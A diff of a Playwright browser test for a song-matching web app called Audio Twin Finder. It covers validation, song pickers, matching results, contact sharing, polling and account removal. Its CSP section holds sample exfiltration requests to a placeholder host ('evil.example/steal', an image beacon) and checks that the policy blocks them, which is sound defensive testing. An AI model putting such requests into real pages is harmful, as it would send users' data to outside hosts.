@@ -1,283 +1,241 @@
-import json, re, sys, time, subprocess, urllib.request, hashlib, secrets, base64
+"""One person's whole journey through the real page (headless Chromium), talking to the real Code.gs through the mock.
+Other people are added straight through the API. Run: python3 tests/test_site.py"""
+import hashlib, json, re
+from common import *
 from playwright.sync_api import sync_playwright
 
-import os, tempfile
-HERE = os.path.dirname(os.path.abspath(__file__)) + '/'
-SC = HERE   # gas_server.js lives next to the tests
-OUT = (os.environ.get('TWINS_OUT') or tempfile.mkdtemp(prefix='twins-shots-')).rstrip('/') + '/'   # screenshots go here
-SITE = os.path.abspath(HERE + '..')
-GS = SITE + '/apps-script/Code.gs'
-MOCK, WEB = 'http://localhost:8797', 'http://localhost:8801'
-API = 'https://script.google.com/macros/s/TESTDEPLOY/exec'
-TEST_CFG = "window.TWINS_CONFIG={API_URL:'%s',POLL_MS:600,POLL_MAX:40};" % API
+with Servers(), sync_playwright() as p:
+    b = launch(p)
+    ctx = b.new_context(viewport={'width': 390, 'height': 844}, device_scale_factor=2, locale='en-IN', permissions=['clipboard-read', 'clipboard-write'])
+    ctx.add_init_script("Object.defineProperty(navigator, 'share', {value: undefined, configurable: true, writable: true});")
+    wire = Wire()
+    wire_context(ctx, wire)
+    page = ctx.new_page()
+    errors = []
+    page.on('pageerror', lambda e: errors.append(str(e)))
+    page.on('console', lambda m: errors.append(m.text) if m.type == 'error' else None)
+    msg = lambda: page.inner_text('#msg')
+    bad_focus = lambda fid: page.get_attribute('#' + fid, 'aria-invalid') == 'true' and active(page) == fid
 
-CATALOG = [("Blinding Lights", "The Weeknd", 'US'), ("Blinding Lights (Radio Edit)", "The Weeknd", 'US'),
-           ("Starboy", "The Weeknd", 'US'), ("Levitating", "Dua Lipa", 'US'), ("Heat Waves", "Glass Animals", 'US'),
-           ("Espresso", "Sabrina Carpenter", 'US'), ("Kanave Kanave", "Anirudh", 'IN'), ("Song Six", "Artist", 'US'),
-           ("Song Seven", "Artist", 'US')]
-def sid(t, a): return re.sub(r'[^a-z0-9]', '', re.sub(r'\(.*?\)', '', t.lower())) + '|' + re.sub(r'[^a-z0-9]', '', a.lower())
-def key(t, a): return hashlib.sha256(sid(t, a).encode()).hexdigest()[:32]
-KEY = {t: key(t, a) for t, a, _ in CATALOG}
+    # ---------- first look ----------
+    page.goto(WEB + '/index.html')
+    check('title', page.title() == 'Audio Twin Finder')
+    check('setup banner hidden when the URL is configured', page.locator('#setup').is_hidden())
+    check('my country is guessed from the browser language', page.input_value('#myCc') == 'IN')
+    check('country lists are complete', page.locator('#twCc option').count() > 230)
+    check('my own country is greyed out on the twin side', opt_disabled(page, '#twCc', 'IN'))
+    check('results and empty panel hidden on a phone at the start', page.locator('#results').is_hidden() and page.locator('#empty').is_hidden())
+    check('button label', page.inner_text('#go') == 'Find my twin')
+    check('vibe-coded footer asks real devs for help and links the repo', 'vibe coded' in page.inner_text('.foot') and page.get_attribute('.vibe a', 'href').startswith('https://github.com/arceas71/arceas71'))
+    check('outbound link is noopener', 'noopener' in page.get_attribute('.vibe a', 'rel'))
+    page.screenshot(path=OUT + '/form-top-mobile.png')
 
-def mock(path, body=None):
-    req = urllib.request.Request(MOCK + path, data=body.encode() if body is not None else None, method='POST' if body is not None else 'GET')
-    with urllib.request.urlopen(req) as r: return json.loads(r.read())
-def secret(): return base64.urlsafe_b64encode(secrets.token_bytes(32)).decode().rstrip('=')
-def seed(name, cc, titles, link=0):
-    r = mock('/exec', json.dumps({'a': 'save', 's': secret(), 'n': name, 'c': cc, 'l': link, 'k': [KEY[t] for t in titles]}))
-    assert r.get('ok'), r
-    mock('/__clock?add=1000')
+    # ---------- CSP is really enforced ----------
+    page.evaluate("var s=document.createElement('script');s.textContent='window.__inl=1';document.body.appendChild(s);s.remove()")
+    check('inline script blocked by CSP', page.evaluate('window.__inl') is None)
+    page.evaluate("new Image().src='https://evil.example/x.png'")
+    r = page.evaluate("fetch('https://evil.example/steal').then(()=>'sent').catch(()=>'blocked')")
+    check('fetch to other origins blocked', r == 'blocked')
+    page.wait_for_timeout(200)
+    v = page.evaluate('window.__csp')
+    check('CSP reports script, img and connect violations', any(x.startswith('script-src') for x in v) and any('evil.example/x.png' in x for x in v) and any('connect-src' in x for x in v), v)
+    page.evaluate('window.__csp.length=0')
 
-fails = []
-def check(name, cond, extra=''):
-    print(('PASS ' if cond else 'FAIL ') + name + ('' if cond else '  -> ' + str(extra)[:300]))
-    if not cond: fails.append(name)
+    # ---------- validation ----------
+    page.click('#go')
+    check("twin's country required, field flagged and focused", 'twin' in msg().lower() and bad_focus('twCc'), msg())
+    page.select_option('#twCc', 'JP')
+    check('twin country is greyed out on my side', opt_disabled(page, '#myCc', 'JP') and not opt_disabled(page, '#myCc', 'IN'))
+    page.click('#go')
+    check('twin city required', 'city' in msg().lower() and bad_focus('twCity'), msg())
+    page.fill('#twCity', 'osaka.com'); page.click('#go')
+    check('link in a city rejected', 'city' in msg().lower() and bad_focus('twCity'), msg())
+    page.fill('#twCity', 'Osaka')
+    page.fill('#twAge', 'ab')
+    check('age box only takes digits', page.input_value('#twAge') == '')
+    page.fill('#twAge', '17'); page.click('#go')
+    check('age under 18 rejected', 'Ages are 18 to 99' in msg() and bad_focus('twAge'), msg())
+    page.fill('#twAge', '27'); page.select_option('#twSign', 'gemini')
+    page.fill('#myCity', '  '); page.click('#go')
+    check('my city required', bad_focus('myCity'), msg())
+    page.fill('#myCity', 'Mumbai'); page.fill('#myAge', '25'); page.select_option('#mySign', 'leo')
+    page.click('#go')
+    check('contact required', 'contact' in msg().lower() and bad_focus('contact'), msg())
+    page.fill('#contact', 'http://x.co'); page.click('#go')
+    check('link as contact rejected', 'No links' in msg(), msg())
+    page.fill('#contact', '@arceas_test'); page.click('#go')
+    check('18+ box required', '18' in msg() and bad_focus('adult'), msg())
+    page.check('#adult')
+    page.evaluate("var s = document.getElementById('myCc'); s.value = 'JP'")
+    page.click('#go')
+    check('same country on both sides rejected', 'another country' in msg() and bad_focus('myCc'), msg())
+    page.evaluate("var s = document.getElementById('myCc'); s.value = 'IN'; s.dispatchEvent(new Event('change'))")
 
-def itunes(route):
-    m = re.search(r'term=([^&]*)', route.request.url); term = urllib.request.unquote(m.group(1)).lower()
-    store = re.search(r'country=([A-Z]+)', route.request.url).group(1)
-    res = [{"trackName": t, "artistName": a, "artworkUrl100": "https://is1-ssl.mzstatic.com/image/thumb/x/100x100bb.jpg"}
-           for t, a, s in CATALOG if s == store and (term in t.lower() or term in a.lower())]
-    route.fulfill(status=200, content_type='application/json', headers={'access-control-allow-origin': '*'}, body=json.dumps({"results": res}))
-def api_route(route):
-    data = mock('/exec', route.request.post_data or '')
-    route.fulfill(status=200, content_type='application/json', headers={'access-control-allow-origin': '*'}, body=json.dumps(data))
-SVG = '<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><rect width="10" height="10" fill="#1ed760"/></svg>'
+    # ---------- gift song picker ----------
+    page.fill('#giftSearch', 'star')
+    page.wait_for_selector('#giftSearch-list .opt:not([aria-disabled="true"])')
+    check('combobox is expanded and has a listbox', page.get_attribute('#giftSearch', 'aria-expanded') == 'true' and page.get_attribute('#giftSearch-list', 'role') == 'listbox')
+    page.keyboard.press('ArrowDown')
+    check('active option is announced', page.get_attribute('#giftSearch', 'aria-activedescendant') == 'giftSearch-opt-0' and page.get_attribute('#giftSearch-opt-0', 'aria-selected') == 'true')
+    page.keyboard.press('Enter')
+    check('gift song added with the keyboard', titles(page, 'giftMount') == ['Starboy'], titles(page, 'giftMount'))
+    check('Enter in a search box never submits the form', page.locator('#results').is_hidden())
+    check('gift box locks after one song', page.is_disabled('#giftSearch') and page.get_attribute('#giftSearch', 'placeholder') == 'Song added')
+    page.click('[aria-label="Remove Starboy"]')
+    check('removing it frees the box and refocuses it', titles(page, 'giftMount') == [] and page.is_enabled('#giftSearch') and active(page) == 'giftSearch', active(page))
+    pick(page, 'giftSearch', 'star', 'Starboy')
+    check('picking with the mouse works too', titles(page, 'giftMount') == ['Starboy'])
 
-def add_song(page, term, expect=None, idx=0):
-    page.fill('#song', term)
-    page.wait_for_function("t => { const o = document.querySelector('#sugs .opt .t'); return o && (!t || o.textContent.toLowerCase().includes(t.toLowerCase())); }", arg=expect)
-    page.locator('#sugs .opt').nth(idx).click()
-def titles(page): return page.locator('#mysongs .song .t').all_inner_texts()
-def twins(page): return page.locator('#results .tw .name > :first-child').all_text_contents()
+    # ---------- top songs picker ----------
+    page.fill('#topSearch', 'blind')
+    page.wait_for_selector('#topSearch-list .opt:not([aria-disabled="true"])')
+    check('radio-edit duplicate collapsed into one result', page.locator('#topSearch-list .opt').count() == 1, page.locator('#topSearch-list .opt').count())
+    page.keyboard.press('Escape')
+    check('Escape closes the suggestions', page.locator('#topSearch-list').is_hidden() and page.get_attribute('#topSearch', 'aria-expanded') == 'false')
+    page.fill('#topSearch', '')
+    pick(page, 'topSearch', 'blind', 'Blinding')
+    pick(page, 'topSearch', 'blind', 'Blinding')
+    check('same song twice is refused politely', 'already' in msg() and titles(page, 'topMount') == ['Blinding Lights'] and page.input_value('#topSearch') == '', msg())
+    pick(page, 'topSearch', 'levit', 'Levitating'); pick(page, 'topSearch', 'espresso', 'Espresso')
+    check('three top songs', titles(page, 'topMount') == ['Blinding Lights', 'Levitating', 'Espresso'], titles(page, 'topMount'))
+    check('counter hint', '3 / 5' in page.inner_text('#topSearch-hint'), page.inner_text('#topSearch-hint'))
+    page.fill('#topSearch', 'kanave')
+    page.wait_for_function("() => { const o = document.querySelector('#topSearch-list .opt .t'); return !!o && o.textContent.includes('Kanave'); }")
+    page.keyboard.press('ArrowDown'); page.keyboard.press('Enter')
+    check('a song sold only in my country is found through the fallback store', titles(page, 'topMount')[-1:] == ['Kanave Kanave'], titles(page, 'topMount'))
+    page.locator('#topMount button', has_text="Can't find it").click()
+    check('add-by-hand opens with the title focused', page.locator('#topSearch-manual').is_visible() and active(page) == 'topSearch-mt', active(page))
+    page.locator('#topSearch-manual button', has_text='Add song').click()
+    check('add-by-hand needs both fields', 'both a title and an artist' in msg(), msg())
+    page.fill('#topSearch-mt', 'My Own Song'); page.keyboard.press('Enter')
+    check('Enter moves on to the artist box', active(page) == 'topSearch-ma', active(page))
+    page.fill('#topSearch-ma', 'Me'); page.keyboard.press('Enter')
+    check('hand-added song appears and the form closes', titles(page, 'topMount')[-1:] == ['My Own Song'] and page.locator('#topSearch-manual').is_hidden(), titles(page, 'topMount'))
+    check('top list locks at five', len(titles(page, 'topMount')) == 5 and page.is_disabled('#topSearch') and 'top 5' in page.get_attribute('#topSearch', 'placeholder'))
+    page.click('[aria-label="Remove My Own Song"]'); page.click('[aria-label="Remove Kanave Kanave"]')
+    check('back to three, box usable again', titles(page, 'topMount') == ['Blinding Lights', 'Levitating', 'Espresso'] and page.is_enabled('#topSearch'), titles(page, 'topMount'))
+    page.screenshot(path=OUT + '/form-filled-mobile.png', full_page=True)
 
-procs = [subprocess.Popen(['node', SC + 'gas_server.js', GS, '8797'], stdout=subprocess.PIPE),
-         subprocess.Popen(['python3', '-m', 'http.server', '8801', '--directory', SITE], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)]
-procs[0].stdout.readline(); time.sleep(0.8)
-try:
-    with sync_playwright() as p:
-        b = p.chromium.launch(executable_path=os.environ.get('CHROME_PATH') or None, args=['--no-sandbox'])
-        ctx = b.new_context(viewport={'width': 390, 'height': 844}, device_scale_factor=2, locale='en-IN',
-                            permissions=['clipboard-read', 'clipboard-write'])
-        ctx.add_init_script("window.__csp=[];document.addEventListener('securitypolicyviolation',e=>window.__csp.push(e.violatedDirective+' '+e.blockedURI));")
-        ctx.route(WEB + '/config.js', lambda r: r.fulfill(status=200, content_type='text/javascript', body=TEST_CFG))
-        ctx.route('https://script.google.com/macros/s/TESTDEPLOY/exec', api_route)
-        ctx.route('https://itunes.apple.com/**', itunes)
-        ctx.route('https://**.mzstatic.com/**', lambda r: r.fulfill(status=200, content_type='image/svg+xml', body=SVG))
-        page = ctx.new_page()
-        errors = []
-        page.on('pageerror', lambda e: errors.append(str(e)))
-        page.on('console', lambda m: errors.append(m.text) if m.type == 'error' else None)
+    # ---------- other people are already there ----------
+    bob_s, bob_pid = seed(side('JP', 'Osaka', 27, 'gemini'), side('IN', 'Mumbai', 25, 'leo'), '@bob_osaka', gift='Levitating', tops=['Starboy', 'Heat Waves'])
+    cara_s, cara_pid = seed(side('JP', 'Osaka-shi'), side('IN', 'Pune', 25), '@cara_jp')
+    eve_s, eve_pid = seed(side('JP', 'Kyoto'), side('IN', 'Mumbai'), '@eve_kyoto')
+    dan_s, dan_pid = seed(side('FR', 'Paris'), side('IN', 'Mumbai'), '@dan_paris')
 
-        # ---------- seeded twins ----------
-        seed('bob', 'IN', ['Blinding Lights', 'Starboy', 'Levitating'])
-        seed('eve', 'IN', ['Levitating', 'Starboy', 'Blinding Lights'])
-        seed('cara', 'US', ['Blinding Lights'])
-        seed('dan', 'IN', ['Espresso'])
-        seed('valid.name', 'IN', ['Blinding Lights'], link=1)
+    # ---------- find the twin ----------
+    page.click('#go')
+    page.wait_for_selector('#cands .cand')
+    idle(page)
+    check('results appear and the form stays', page.locator('#results').is_visible() and page.locator('#f').is_visible())
+    check('best first: strong, good, possible', tiers(page) == ['Strong match', 'Good match', 'Possible match'], tiers(page))
+    check('count and label', page.inner_text('#big') == '3' and 'possible twins' in page.inner_text('#bigText') and 'strong match' in page.inner_text('#bigText'), page.inner_text('#bigText'))
+    c = [page.locator('#cands .cand').nth(i) for i in range(3)]
+    txt0 = c[0].inner_text()
+    check('strong card: all eight clues match and read as four lines, none contradict', c[0].locator('.clues li.ok').count() == 4 and c[0].locator('.clues li.no').count() == 0
+          and all(w in txt0 for w in ['Both cities match', 'Each gift song', 'Both ages match', 'Both star signs match']), txt0)
+    check('good card: two clues match, the other city does not fit', c[1].locator('.clues li.ok').count() == 2 and c[1].locator('.clues li.no').count() == 1 and 'Your city is not the one on their card' in c[1].inner_text(), c[1].inner_text())
+    check('possible card: one match, one mismatch', c[2].locator('.clues li.ok').count() == 1 and c[2].locator('.clues li.no').count() == 1 and 'Their city is not the one on your card' in c[2].inner_text(), c[2].inner_text())
+    shown = page.inner_text('#results').lower()
+    check('nothing about other people is shown, only clue results', not any(w in shown for w in ['bob', 'cara', 'pune', 'kyoto', 'paris', '@']), shown)
+    saves = wire.of('save')
+    my_secret = page.evaluate("JSON.parse(localStorage.getItem('audiotwin.v1')).secret")
+    owner = 'o' + hashlib.sha256(my_secret.encode()).hexdigest()
+    check('one save, with a browser-made 43-char secret', len(saves) == 1 and re.fullmatch(r'[A-Za-z0-9_-]{43}', saves[0]['s']) is not None and saves[0]['s'] == my_secret)
+    blob = json.dumps(wire.bodies)
+    check('song titles never leave the browser, only hashes', not any(t in blob for t in ['Starboy', 'Levitating', 'Espresso', 'Blinding']) and re.fullmatch(r'[a-f0-9]{32}', saves[0]['e']['g']) is not None and len(saves[0]['e']['t']) == 3)
+    check('the sheet holds a hash of my secret, never the secret', my_secret not in json.dumps(mock('/__dump')) and owner in json.dumps(mock('/__dump')))
 
-        page.goto(WEB + '/index.html')
-        check('title', page.title() == 'Spotify Twins')
-        check('setup banner hidden when configured', not page.locator('#setup').is_visible())
-        check('country default from locale (en-IN -> IN)', page.input_value('#cc') == 'IN')
-        check('country list is big + has placeholder', page.locator('#cc option').count() > 200)
-        check('button label', page.inner_text('#go') == 'Find my twins')
+    # ---------- update (and the server cooldown) ----------
+    page.fill('#contact', '@arceas_new')
+    page.click('#go'); idle(page)
+    check('server cooldown message reaches the user', 'Slow down' in msg() and 'err' in page.get_attribute('#msg', 'class'), msg())
+    check('results stay up after a failed update', page.locator('#cands .cand').count() == 3)
+    tick(6)
+    page.click('#go'); idle(page)
+    check('update goes through, message cleared', msg() == '', msg())
+    rows = [r for r in mock('/__dump')[1:] if r and r[0]]
+    check('still exactly one row for me (five people in total)', len([r for r in rows if r[0] == owner]) == 1 and len(rows) == 5, (len(rows)))
 
-        # ---------- CSP actually enforced ----------
-        page.evaluate("var s=document.createElement('script');s.textContent='window.__inl=1';document.body.appendChild(s)")
-        check('inline script blocked by CSP', page.evaluate('window.__inl') is None)
-        page.evaluate("var i=new Image();i.src='https://evil.example/x.png';document.body.appendChild(i)")
-        r = page.evaluate("fetch('https://evil.example/steal').then(()=>'sent').catch(()=>'blocked')")
-        check('fetch to other origins blocked', r == 'blocked')
-        page.wait_for_timeout(200)
-        v = page.evaluate('window.__csp')
-        check('CSP reported img + connect + script violations', any(x.startswith('script-src') for x in v) and any('evil.example/x.png' in x for x in v) and any('connect-src' in x for x in v), v)
-        page.evaluate('window.__csp.length=0')
+    # ---------- not them ----------
+    page.locator('#cands .cand').nth(2).get_by_role('button', name='Not them').click()
+    check('first tap only arms the dismissal', 'Hide for good?' in page.locator('#cands .cand').nth(2).inner_text() and page.locator('#cands .cand').count() == 3)
+    page.get_by_role('button', name='Hide for good?').click()
+    page.wait_for_function("() => document.querySelectorAll('#cands .cand').length === 2")
+    check('dismissed card is gone and the count follows', tiers(page) == ['Strong match', 'Good match'] and page.inner_text('#big') == '2', page.inner_text('#big'))
+    check('keyboard focus is not dropped onto the page body', active(page) != 'BODY', active(page))
+    check('the server hides it for me too', eve_pid not in [x['pid'] for x in cands_of(my_secret)])
+    check('and hides me for them', cands_of(eve_s) == [], cands_of(eve_s))
 
-        # ---------- search + combobox ----------
-        page.fill('#song', 'blind')
-        page.wait_for_selector('#sugs .opt:not([aria-disabled="true"])')
-        check('combobox expanded', page.get_attribute('#song', 'aria-expanded') == 'true')
-        check('radio-edit duplicate collapsed', page.locator('#sugs .opt').count() == 1, page.locator('#sugs .opt').count())
-        page.keyboard.press('ArrowDown')
-        check('active option announced', page.get_attribute('#song', 'aria-activedescendant') == 'opt-0' and page.get_attribute('#opt-0', 'aria-selected') == 'true')
-        page.keyboard.press('Enter')
-        check('Enter adds song, list closes', titles(page) == ['Blinding Lights'] and page.get_attribute('#song', 'aria-expanded') == 'false')
-        check('Enter in search never submits form', page.locator('#results .hero').count() == 0 or not page.locator('#results').is_visible())
-        page.fill('#song', 'blind'); page.wait_for_selector('#sugs .opt:not([aria-disabled="true"])'); page.keyboard.press('Escape')
-        check('Escape closes list', page.locator('#sugs').is_hidden())
-        add_song(page, 'blind', 'Blinding')
-        check('duplicate rejected, box cleared, list closed', 'already' in page.inner_text('#msg') and len(titles(page)) == 1 and page.input_value('#song') == '' and page.locator('#sugs').is_hidden())
-        add_song(page, 'starboy', 'Starboy'); add_song(page, 'levit', 'Levitating')
-        check('3 songs, numbered', titles(page) == ['Blinding Lights', 'Starboy', 'Levitating'] and page.locator('#mysongs .rk').all_inner_texts() == ['1', '2', '3'])
-        page.fill('#song', 'kanave'); page.wait_for_function("() => document.querySelector('#sugs .opt .t') && document.querySelector('#sugs .opt .t').textContent.includes('Kanave')")
-        check('local-only song found via country store fallback', 'Kanave Kanave' in page.inner_text('#sugs')); page.keyboard.press('Escape'); page.fill('#song', '')
+    # ---------- yes, that's them ----------
+    c0 = page.locator('#cands .cand').nth(0)
+    c0.get_by_role('button', name="Yes, that's them").click()
+    check('asks before sharing my contact', 'Share yours with this person?' in c0.inner_text(), c0.inner_text())
+    c0.get_by_role('button', name='Cancel').click()
+    check('cancel goes back to the two buttons', c0.get_by_role('button', name="Yes, that's them").count() == 1 and c0.get_by_role('button', name='Not them').count() == 1)
+    c0.get_by_role('button', name="Yes, that's them").click()
+    c0.get_by_role('button', name='Yes, share').click()
+    page.wait_for_function("() => { const s = document.querySelector('#cands .cand .st'); return !!s && s.textContent === 'Waiting for them'; }")
+    check('now waiting: no yes-button, no contact shown', c0.get_by_role('button', name="Yes, that's them").count() == 0 and c0.locator('.cv').count() == 0)
+    inc = [x for x in cands_of(bob_s) if x['state'] == 'incoming']
+    check('bob sees my yes, but not my contact', len(inc) == 1 and 'contact' not in inc[0], inc)
+    r = api({'a': 'confirm', 's': bob_s, 'pid': inc[0]['pid']})
+    check('bob saying yes completes it and hands him my latest contact', r.get('state') == 'mutual' and r.get('contact') == '@arceas_new', r)
+    page.wait_for_selector('#cands .cand .cv', timeout=8000)
+    check('I see his contact once it is mutual', page.inner_text('#cands .cand .cv') == '@bob_osaka' and c0.locator('.st').text_content() == 'Matched', c0.inner_text())
+    c0.get_by_role('button', name='Copy').click()
+    page.wait_for_function("() => /Copied/.test(document.querySelector('#cands .cand .contact-box button').textContent)")
+    check('copy puts the contact on the clipboard', page.evaluate('navigator.clipboard.readText()') == '@bob_osaka')
+    page.screenshot(path=OUT + '/matched-mobile.png', full_page=True)
+    check('no CSP violations during normal use', page.evaluate('window.__csp.length') == 0, page.evaluate('window.__csp'))
+    for w in (390, 320, 768):
+        page.set_viewport_size({'width': w, 'height': 800}); page.wait_for_timeout(120)
+        check('no horizontal overflow at %dpx' % w, page.evaluate('document.documentElement.scrollWidth <= window.innerWidth'), page.evaluate('document.documentElement.scrollWidth'))
+    page.set_viewport_size({'width': 390, 'height': 844})
 
-        # ---------- reorder (keyboard) ----------
-        page.click('[aria-label="Move Levitating up"]')
-        check('reordered', titles(page) == ['Blinding Lights', 'Levitating', 'Starboy'], titles(page))
-        check('focus stays on moved item', page.evaluate("document.activeElement.getAttribute('aria-label')") == 'Move Levitating up')
-        check('first item cannot move up', page.is_disabled('[aria-label="Move Blinding Lights up"]'))
+    # ---------- polling ----------
+    seed(side('JP', 'Osaka', 27), side('IN', 'Mumbai', 25), '@zed_jp', gift='Heat Waves', tops=['Levitating'])
+    page.wait_for_function("() => document.querySelectorAll('#cands .cand').length === 3", timeout=8000)
+    check('polling finds a newly added twin by itself', page.inner_text('#big') == '3')
+    check('polling uses the cheap "nothing changed" reply', any('v' in x for x in wire.of('status')) and any(r.get('same') is True for r in wire.replies))
 
-        # ---------- validation ----------
-        page.click('#go')
-        check('name required', 'name' in page.inner_text('#msg').lower())
-        page.fill('#name', 'check www.spam.xyz'); page.click('#go')
-        check('link in name rejected', 'links' in page.inner_text('#msg').lower())
-        page.fill('#name', 'has space'); page.check('#link'); page.click('#go')
-        check('spotify-link needs valid id', 'Spotify usernames' in page.inner_text('#msg'))
-        page.uncheck('#link')
-        page.screenshot(path=OUT + 'form-mobile.png', full_page=True)
+    # ---------- share ----------
+    page.click('#invite')
+    page.wait_for_function("() => /Copied/.test(document.getElementById('status').textContent)")
+    clip = page.evaluate('navigator.clipboard.readText()')
+    check('share falls back to copying text with a clean page link', 'Audio Twin' in clip and clip.endswith('/index.html'), clip)
+    page.evaluate("Object.defineProperty(navigator, 'share', {value: (d) => { window.__shared = d; return Promise.resolve(); }, configurable: true, writable: true})")
+    page.click('#invite')
+    check('with a share sheet it shares title, text and the url', page.evaluate('window.__shared && window.__shared.url') == WEB + '/index.html')
 
-        # ---------- join + results ----------
-        page.fill('#name', 'arceas'); page.click('#go')
-        page.wait_for_selector('#results .tw')
-        check('results visible, empty state hidden', page.locator('#results').is_visible() and page.locator('#empty').is_hidden())
-        check('twins ranked by closeness', twins(page)[:3] == ['bob', 'eve', 'valid.name'] or twins(page)[:2] == ['bob', 'eve'], twins(page))
-        pcts = page.locator('#results .tw .pct').all_inner_texts()
-        check('percent: bob 95, eve 90', pcts[:2] == ['95%', '90%'], pcts)
-        check('count + label', page.inner_text('#results .big') == '4' and 'twins found' in page.inner_text('#results .bigl'), page.inner_text('#results .big'))
-        check('closest badge on first', page.locator('#results .tw').first.locator('.badge').text_content() == 'Closest')
-        first_pills = page.locator('#results .tw').first.locator('.pill').all_inner_texts()
-        check('same-rank pill has tick, others none', first_pills[0].startswith('✓') and not first_pills[1].startswith('✓'), first_pills)
-        check('self not listed', 'arceas' not in twins(page))
-        check('profile link only when flagged + exact host', page.locator('#results a').count() == 1 and page.get_attribute('#results a', 'href') == 'https://open.spotify.com/user/valid.name' and 'noopener' in page.get_attribute('#results a', 'rel'))
-        check('strip shows listed + label changed', 'listed as' in page.inner_text('#mine') and page.inner_text('#go') == 'Update & find twins')
-        check('stored locally', mock('/__calls')['doPost'] > 0 and page.evaluate("JSON.parse(localStorage.getItem('twins.v2')).name") == 'arceas')
-        page.screenshot(path=OUT + 'results-mobile.png', full_page=True)
+    # ---------- coming back later ----------
+    for i in range(4): seed(side('BR', 'Sao Paulo'), side('DE', 'Berlin'), '@filler%d' % i)
+    tick(400)
+    page.reload()
+    page.wait_for_selector('#cands .cand')
+    page.wait_for_function("() => !document.getElementById('joined').hidden")
+    mine_form = [page.input_value(x) for x in ('#twCc', '#twCity', '#twAge', '#twSign', '#myCc', '#myCity', '#myAge', '#mySign', '#contact')]
+    check('returning visitor: form is filled in again', mine_form == ['JP', 'Osaka', '27', 'gemini', 'IN', 'Mumbai', '25', 'leo', '@arceas_new'] and page.is_checked('#adult'), mine_form)
+    check('returning visitor: songs are back', titles(page, 'giftMount') == ['Starboy'] and titles(page, 'topMount') == ['Blinding Lights', 'Levitating', 'Espresso'])
+    check('returning visitor: results load by themselves, matched first', page.inner_text('#big') == '3' and page.locator('#cands .cand .st').first.text_content() == 'Matched' and page.inner_text('#go') == 'Update and look again')
+    active_rows = len([r for r in mock('/__dump')[1:] if r and r[0]])
+    check('people counter shows the real number', page.inner_text('#joined') == '%d people have added their card.' % active_rows, page.inner_text('#joined'))
+    check('expiry note uses the server clock (45 days left)', 'expires in 45 days' in page.inner_text('#mineText'), page.inner_text('#mineText'))
 
-        # ---------- country filter ----------
-        page.locator('#results .chip').nth(1).click()
-        page.wait_for_function("() => !document.querySelector('#results .skel')")
-        check('country filter uses server + hides US', 'cara' not in twins(page) and 'bob' in twins(page) and 'in India' in page.inner_text('#results .bigl'), twins(page))
-        page.locator('#results .chip').nth(0).click(); page.wait_for_function("() => !document.querySelector('#results .skel')")
-        check('back to all', 'cara' in twins(page))
+    # ---------- remove me ----------
+    page.click('#removeMe')
+    check('first tap only arms the removal', page.inner_text('#removeMe') == 'Tap again to confirm' and any(r and r[0] == owner for r in mock('/__dump')[1:]))
+    page.click('#removeMe')
+    page.wait_for_function("() => document.getElementById('results').hidden")
+    check('removed from the sheet', not any(r and r[0] == owner for r in mock('/__dump')[1:]))
+    check('local entry cleared and panel hidden', page.evaluate("localStorage.getItem('audiotwin.v1')") is None and page.locator('#results').is_hidden())
+    check('says so, and the button is back to its first label', 'Removed' in msg() and page.inner_text('#go') == 'Find my twin', msg())
+    check('bob no longer sees me', all(x['state'] != 'mutual' for x in cands_of(bob_s)))
+    n1 = len(wire.of('status')); page.wait_for_timeout(1500)
+    check('polling stops after removal', len(wire.of('status')) == n1)
 
-        # ---------- polling picks up a new twin ----------
-        seed('zed', 'IN', ['Blinding Lights'])
-        page.wait_for_function("() => document.querySelector('#results .list').innerText.includes('zed')", timeout=6000)
-        check('polling adds zed', True)
-
-        # ---------- share ----------
-        page.click('#results >> text=Share'); page.wait_for_timeout(300)
-        check('share falls back to copy', 'copied' in page.inner_text('#results .status').lower(), page.inner_text('#results .status'))
-
-        # ---------- returning visitor (same storage) ----------
-        mock('/__clock?add=10000')
-        page.reload(); page.wait_for_selector('#results .tw')
-        check('auto-loads twins after reload', 'bob' in twins(page) and page.inner_text('#results .big') == '5')
-        check('form prefilled', page.input_value('#name') == 'arceas' and titles(page) == ['Blinding Lights', 'Levitating', 'Starboy'])
-        check('listed strip + update label', 'arceas' in page.inner_text('#mine') and page.inner_text('#go') == 'Update & find twins')
-
-        # ---------- update entry ----------
-        page.click('[aria-label="Remove Starboy"]'); page.click('#go'); page.wait_for_selector('#results .tw')
-        page.wait_for_timeout(300)
-        rows = [r for r in mock('/__dump')[1:] if r[0] != '']
-        sec = page.evaluate("JSON.parse(localStorage.getItem('twins.v2')).secret")
-        mine = [r for r in rows if r[0] == 'o' + hashlib.sha256(sec.encode()).hexdigest()]
-        check('update replaced my rows (2 songs)', len(mine) == 2, mine)
-
-        # ---------- remove me (two step) ----------
-        page.click('#removeMe')
-        check('first tap only arms', page.inner_text('#removeMe') == 'Tap again to confirm' and len([r for r in mock('/__dump')[1:] if r[0] == mine[0][0]]) == 2)
-        page.click('#removeMe'); page.wait_for_function("() => document.querySelector('#mine').hidden")
-        check('removed from sheet', not any(r[0] == mine[0][0] for r in mock('/__dump')[1:]))
-        check('local entry cleared, results hidden', page.evaluate("localStorage.getItem('twins.v2')") is None and page.locator('#results').is_hidden())
-        check('say removed', 'Removed' in page.inner_text('#msg'))
-
-        # ---------- just look ----------
-        page.check('input[value=look]')
-        check('look hides name, new label', page.locator('#nameWrap').is_hidden() and page.inner_text('#go') == 'Look up twins')
-        before = len(mock('/__dump'))
-        page.click('#go'); page.wait_for_selector('#results .tw')
-        check('look mode finds twins but writes nothing', len(mock('/__dump')) == before and page.locator('#mine').is_hidden())
-        page.screenshot(path=OUT + 'results-look.png')
-
-        # ---------- server errors reach the user ----------
-        page.check('input[value=join]'); page.fill('#name', 'second'); page.click('#go'); page.wait_for_selector('#go:not([disabled])')
-        page.wait_for_timeout(300)
-        page.click('#go'); page.wait_for_selector('#go:not([disabled])'); page.wait_for_timeout(200)
-        check('server cooldown message shown', 'Slow down' in page.inner_text('#msg'), page.inner_text('#msg'))
-
-        # ---------- backend down ----------
-        ctx.route('https://script.google.com/macros/s/TESTDEPLOY/exec', lambda r: r.abort())
-        page.click('#go'); page.wait_for_selector('#go:not([disabled])')
-        check('offline/unreachable message', "reach the server" in page.inner_text('#msg') or "offline" in page.inner_text('#msg').lower(), page.inner_text('#msg'))
-        ctx.route('https://script.google.com/macros/s/TESTDEPLOY/exec', api_route)
-
-        real_errors = [e for e in errors if 'Failed to load resource' not in e and 'ERR_FAILED' not in e and 'net::' not in e and 'evil.example' not in e and 'Content Security Policy' not in e]
